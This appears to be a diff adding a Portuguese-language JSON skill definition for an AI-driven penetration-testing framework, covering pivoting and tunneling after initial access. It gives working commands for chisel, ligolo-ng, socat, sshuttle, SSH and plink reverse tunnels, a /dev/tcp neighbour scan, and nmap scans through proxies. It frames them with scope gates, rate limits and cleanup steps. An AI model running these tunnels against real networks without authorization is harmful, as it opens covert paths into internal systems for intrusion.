@@ -1,0 +1,292 @@
+{
+  "skill": "pivoting-tunneling",
+  "group": "operations",
+  "routed_by": "artifact",
+  "signals": [],
+  "tier": "padrao",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para criar processo, porta ou binário no pivô",
+      "on_missing": "Use só o que é nativo e não grava nada (`ssh -L`, `ssh -D`, `ssh -J`) ou pergunte"
+    },
+    {
+      "contract_field": "Limite de taxa",
+      "applies_when": "Para varrer pelo túnel ou a partir do pivô",
+      "on_missing": "Limite-se a testar o `host:porta` que motivou o túnel"
+    },
+    {
+      "contract_field": "Provas OOB e cloud",
+      "applies_when": "Para túnel reverso com a máquina de ataque fora da rede do cliente",
+      "on_missing": "Use encaminhamento direto, ou outra técnica da tabela"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "chisel reverso (SOCKS)",
+      "when": "Pivô só sai por HTTP; vários destinos",
+      "cmd": "# máquina de ataque:\nchisel server --host <ip_da_interface_do_pivo> -p 8000 --reverse --auth 'pt:<senha_longa>'\n# pivô:\n./pt-<id>-chisel client --auth 'pt:<senha_longa>' <ip_da_maquina_de_ataque>:8000 R:127.0.0.1:1080:socks",
+      "rate_param": "",
+      "produces": "SOCKS pela máquina de ataque"
+    },
+    {
+      "name": "chisel direto (porta)",
+      "when": "Pivô aceita entrada; uma porta",
+      "cmd": "# pivô:\n./pt-<id>-chisel server --host <ip_do_pivo_na_rede_de_acesso> -p 8000 --auth 'pt:<senha_longa>'\n# máquina de ataque:\nchisel client --auth 'pt:<senha_longa>' <pivo>:8000 127.0.0.1:1234:<ip_interno>:80",
+      "rate_param": "",
+      "produces": "Porta interna encaminhada"
+    },
+    {
+      "name": "chisel: remoção",
+      "when": "Fim do uso",
+      "cmd": "# pivô:\npkill -f pt-<id>-chisel; rm ./pt-<id>-chisel\n# máquina de ataque: encerrar o `chisel server`",
+      "rate_param": "",
+      "produces": "Cliente, servidor e binário encerrados"
+    },
+    {
+      "name": "socat: relay de porta",
+      "when": "Sem SSH, só socat",
+      "cmd": "# pivô: só a máquina de ataque pode conectar\nsocat TCP-LISTEN:18080,bind=<ip_do_pivo_na_rede_de_acesso>,range=<ip_da_maquina_de_ataque>/32,fork,reuseaddr TCP:<ip_interno>:80\n# máquina de ataque:\ncurl http://<pivo>:18080/",
+      "rate_param": "",
+      "produces": "Porta TCP relayada, origem restrita"
+    },
+    {
+      "name": "Descoberta no pivô (Linux)",
+      "when": "Passo 2",
+      "cmd": "ss -tlnp; ss -ulnp          # escuta TCP e UDP, inclusive 127.0.0.1 (netstat -antup onde não há ss)\nip -br addr                 # interfaces: procure sub-rede diferente da sua\nip route                    # para onde o pivô sabe ir\nip neigh                    # vizinhos já conhecidos, sem enviar pacote\ncat /etc/hosts /etc/resolv.conf",
+      "rate_param": "",
+      "produces": "Portas, interfaces, rotas e vizinhos"
+    },
+    {
+      "name": "Descoberta no pivô (Windows)",
+      "when": "Passo 2",
+      "cmd": "netstat -ano\nipconfig /all\nroute print\narp -a",
+      "rate_param": "",
+      "produces": "Portas, IPs, rotas e ARP"
+    },
+    {
+      "name": "Teste de rota",
+      "when": "Passo 6",
+      "cmd": "nc -zv 127.0.0.1 <porta_local>                         # encaminhamento de porta\nproxychains4 -q nc -zv <ip_interno> <porta>            # SOCKS\ncurl -s -o /dev/null -w '%{http_code}\\n' --socks5-hostname 127.0.0.1:1080 http://<ip_interno>/\nnc -zv <ip_interno> <porta>                            # rede roteada (ligolo-ng, sshuttle)",
+      "rate_param": "",
+      "produces": "Código de resposta do host:porta interno"
+    },
+    {
+      "name": "Varredura por SOCKS (nmap)",
+      "when": "Passo 7; túnel SOCKS",
+      "cmd": "proxychains4 -q nmap -sT -Pn -n --max-rate <limite> -p 22,80,443,445,3389 <ip_interno>",
+      "rate_param": "--max-rate",
+      "produces": "Portas abertas pelo SOCKS"
+    },
+    {
+      "name": "Varredura por rede roteada (nmap)",
+      "when": "Passo 7; ligolo/sshuttle",
+      "cmd": "nmap -sT -Pn -n --max-rate <limite> -p 22,80,443,445 <ip_interno>",
+      "rate_param": "--max-rate",
+      "produces": "Portas TCP internas"
+    },
+    {
+      "name": "Varredura ampla por rede roteada",
+      "when": "Passo 7; ligolo",
+      "cmd": "nmap -sT -Pn -n --max-rate <limite> -p 22,80,443,445,3389 <ip_interno>\nnmap -sU -Pn -n --max-rate <limite> -p 53,161 <ip_interno>\nnmap -sn -PE -n <ip_interno>                             # descoberta por eco ICMP",
+      "rate_param": "--max-rate",
+      "produces": "TCP, UDP e descoberta ICMP"
+    },
+    {
+      "name": "Varredura mínima sem binário",
+      "when": "Passo 7; sem ferramenta no pivô",
+      "cmd": "# uma porta, hosts da tabela de vizinhos, sem enviar binário (bash com /dev/tcp):\nfor h in $(ip neigh | awk '{print $1}'); do\n  (timeout 1 bash -c \"echo >/dev/tcp/$h/445\") 2>/dev/null && echo \"$h:445 aberto\"\ndone",
+      "rate_param": "manual: lista curta de portas (Limite de taxa)",
+      "produces": "Portas de vizinhos por /dev/tcp"
+    },
+    {
+      "name": "SSH encadeado: porta (-J -L)",
+      "when": "Passo 8; segundo salto por SSH",
+      "cmd": "ssh -N -J <user1>@<host1> -L 127.0.0.1:18443:<ip_em_C>:443 <user2>@<host2>",
+      "rate_param": "",
+      "produces": "Porta de host C pela cadeia"
+    },
+    {
+      "name": "SSH encadeado: SOCKS (-J -D)",
+      "when": "Passo 8; segundo salto por SSH",
+      "cmd": "ssh -N -J <user1>@<host1> -D 127.0.0.1:1081 <user2>@<host2>",
+      "rate_param": "",
+      "produces": "SOCKS para a rede do segundo salto"
+    },
+    {
+      "name": "ligolo encadeado: agente no 2º salto",
+      "when": "Passo 8; ligolo",
+      "cmd": "# host 2:\n./pt-<id>-agent -connect <ip_do_host1_na_rede_B>:11601 -accept-fingerprint <fingerprint>",
+      "rate_param": "",
+      "produces": "Agente do host 2 conectado ao host 1"
+    },
+    {
+      "name": "ligolo encadeado: interface e rota (rede C)",
+      "when": "Passo 8; ligolo",
+      "cmd": "sudo ip tuntap add user \"$(whoami)\" mode tun pt-ligolo2 && sudo ip link set pt-ligolo2 up\nsudo ip route add <sub-rede_C> dev pt-ligolo2",
+      "rate_param": "",
+      "produces": "Rota para a sub-rede C pela interface ligolo2"
+    },
+    {
+      "name": "ligolo: interface e proxy",
+      "when": "Passo 5; rede inteira",
+      "cmd": "sudo ip tuntap add user \"$(whoami)\" mode tun pt-ligolo\nsudo ip link set pt-ligolo up\n./proxy -selfcert -laddr <ip_da_interface_do_pivo>:11601",
+      "rate_param": "",
+      "produces": "Interface tun e proxy na máquina de ataque"
+    },
+    {
+      "name": "ligolo: agente no pivô",
+      "when": "Passo 5; rede inteira",
+      "cmd": "./pt-<id>-agent -connect <ip_da_maquina_de_ataque>:11601 -accept-fingerprint <fingerprint mostrado pelo proxy>",
+      "rate_param": "",
+      "produces": "Agente conectado ao proxy"
+    },
+    {
+      "name": "ligolo: rota da sub-rede",
+      "when": "Passo 5",
+      "cmd": "sudo ip route add <sub-rede_em_escopo> dev pt-ligolo",
+      "rate_param": "",
+      "produces": "Rota para a sub-rede em escopo"
+    },
+    {
+      "name": "ligolo: loopback do agente",
+      "when": "Passo 6; serviço em loopback do pivô",
+      "cmd": "sudo ip route add 240.0.0.1/32 dev pt-ligolo\ncurl http://240.0.0.1:8080/",
+      "rate_param": "",
+      "produces": "Acesso ao loopback do pivô por 240.0.0.1"
+    },
+    {
+      "name": "ligolo: remoção",
+      "when": "Passo 10",
+      "cmd": "# máquina de ataque:\nsudo ip route del <sub-rede_em_escopo> dev pt-ligolo\nsudo ip route del 240.0.0.1/32 dev pt-ligolo 2>/dev/null\nsudo ip link del pt-ligolo\n# pivô:\npkill -f pt-<id>-agent; rm ./pt-<id>-agent",
+      "rate_param": "",
+      "produces": "Rotas e interface removidas"
+    },
+    {
+      "name": "sshuttle: sub-redes",
+      "when": "Passo 5; TCP de sub-redes",
+      "cmd": "sshuttle -r <user>@<pivo> <sub-rede_em_escopo>\nsshuttle --dns -r <user>@<pivo> <sub-rede_em_escopo>          # resolve nomes pelo pivô\nsshuttle -r <user>@<pivo> <sub-rede_A> <sub-rede_B> -x <ip_a_excluir>",
+      "rate_param": "",
+      "produces": "TCP (e DNS) das sub-redes em escopo"
+    },
+    {
+      "name": "SSH -L: serviço em loopback do pivô",
+      "when": "Passo 5",
+      "cmd": "ssh -N -L 127.0.0.1:8080:127.0.0.1:8080 <user>@<pivo>\n# na máquina de ataque: curl http://127.0.0.1:8080/",
+      "rate_param": "",
+      "produces": "Porta em loopback do pivô encaminhada"
+    },
+    {
+      "name": "SSH -L: porta de host interno",
+      "when": "Passo 5",
+      "cmd": "ssh -N -L 127.0.0.1:13306:<ip_interno>:3306 <user>@<pivo>",
+      "rate_param": "",
+      "produces": "Uma porta TCP interna encaminhada"
+    },
+    {
+      "name": "SSH -D: SOCKS",
+      "when": "Passo 5; vários destinos",
+      "cmd": "ssh -N -D 127.0.0.1:1080 <user>@<pivo>",
+      "rate_param": "",
+      "produces": "SOCKS pela máquina de ataque"
+    },
+    {
+      "name": "SSH -J: sessão em host interno",
+      "when": "Passo 5; só uma sessão",
+      "cmd": "ssh -J <user>@<pivo> <user_interno>@<ip_interno>",
+      "rate_param": "",
+      "produces": "Sessão SSH ao host interno"
+    },
+    {
+      "name": "Usuário de túnel restrito (reverso)",
+      "when": "Passo 4; túnel reverso por SSH",
+      "cmd": "sudo useradd -m -s /usr/sbin/nologin pt-tunel\nsudo install -d -m 700 -o pt-tunel -g pt-tunel ~pt-tunel/.ssh\n# depois de gerar a chave no pivô (abaixo), cole a pública com as restrições:\necho 'restrict,port-forwarding,permitlisten=\"127.0.0.1:2222\" ssh-ed25519 AAAA… pt-<id>' | sudo tee ~pt-tunel/.ssh/authorized_keys",
+      "rate_param": "",
+      "produces": "Usuário sem shell, chave restrita a forwarding"
+    },
+    {
+      "name": "SSH -R: túnel reverso",
+      "when": "Passos 4-5; pivô só sai",
+      "cmd": "ssh-keygen -t ed25519 -N '' -f /dev/shm/pt-<id>-key -C pt-<id>\nssh -N -i /dev/shm/pt-<id>-key -o UserKnownHostsFile=/dev/shm/pt-<id>-kh -o StrictHostKeyChecking=accept-new \\\n    -R 127.0.0.1:2222:<ip_interno>:22 pt-tunel@<ip_da_maquina_de_ataque>",
+      "rate_param": "",
+      "produces": "Porta interna em loopback da máquina de ataque"
+    },
+    {
+      "name": "Túnel reverso: remoção",
+      "when": "Passo 10",
+      "cmd": "# no pivô:\npkill -f 'pt-<id>-key'; rm /dev/shm/pt-<id>-key /dev/shm/pt-<id>-key.pub /dev/shm/pt-<id>-kh\n# na máquina de ataque:\nsudo userdel -r pt-tunel",
+      "rate_param": "",
+      "produces": "Chave, processo e usuário removidos"
+    },
+    {
+      "name": "plink.exe: túnel reverso (Windows)",
+      "when": "Passo 5; pivô Windows sem OpenSSH",
+      "cmd": ":: chave gerada na máquina de ataque para o usuário pt-tunel, convertida para .ppk e enviada ao pivô\nplink.exe -batch -N -i C:\\Users\\Public\\pt-<id>\\pt.ppk -hostkey \"<fingerprint SHA256 da máquina de ataque>\" ^\n  -R 127.0.0.1:3389:<ip_interno>:3389 pt-tunel@<ip_da_maquina_de_ataque>",
+      "rate_param": "",
+      "produces": "Porta interna exposta pela máquina de ataque"
+    }
+  ],
+  "finding": {
+    "emits": false,
+    "reviewer_requires": "Não emite achado próprio: entrega rota provada. A prova de rota é uma conexão TCP da máquina de ataque a um `host:porta` interno que antes não respondia (`nc -zv`, `curl` ou `nmap -sT -Pn` marcando `open`), com comando e saída guardados, e o túnel aberto registrado na tabela de alterações com o comando de remoção completo. Túnel que não sobe ou cai é `inconclusiva` (sem resposta), nunca \"sem rota\"."
+  },
+  "exit": "Cada destino em escopo que motivou o trabalho tem veredito da tabela, com comando e saída no `log.md`, e o inventário lista destino, porta e método. Cada túnel, porta, processo, rota, interface, usuário, chave e binário está na tabela de alterações, removido e conferido, ou aberto com a skill dependente e o comando de remoção. Pedido parcial: o `host:porta` pedido tem veredito; o resto da superfície vista fica não testado. Pare antes em condição de parada, pivô instável ou salto fora do escopo.",
+  "next": [
+    {
+      "when": "Rota estabelecida até um serviço web",
+      "skill": "web-exploitation"
+    },
+    {
+      "when": "Rota a um serviço e a pergunta é autorização ou sessão",
+      "skill": "web-api-authorization"
+    },
+    {
+      "when": "Rota a um serviço cujo artefato central é um JWT",
+      "skill": "jwt-pentest"
+    },
+    {
+      "when": "Rota estabelecida até o DC ou serviço de domínio",
+      "skill": "active-directory"
+    },
+    {
+      "when": "Acesso obtido a um host interno pelo túnel",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Host interno Linux alcançado pelo túnel e a pergunta é elevar",
+      "skill": "privesc-linux"
+    },
+    {
+      "when": "Host interno Windows alcançado pelo túnel e a pergunta é elevar",
+      "skill": "privesc-windows"
+    },
+    {
+      "when": "Rota parcial, sem rota, ou rede nova sem próximo passo",
+      "skill": "progression"
+    },
+    {
+      "when": "Destino visto fora do escopo",
+      "skill": "engagement-recon"
+    },
+    {
+      "when": "Prova concluída e túneis fechados",
+      "skill": "report-retest"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "Escolha da técnica",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "eb1c807ca57c4a85049daa834fde75622bb23d73bc3da5c9f041ecc32ee9cff6"
+}
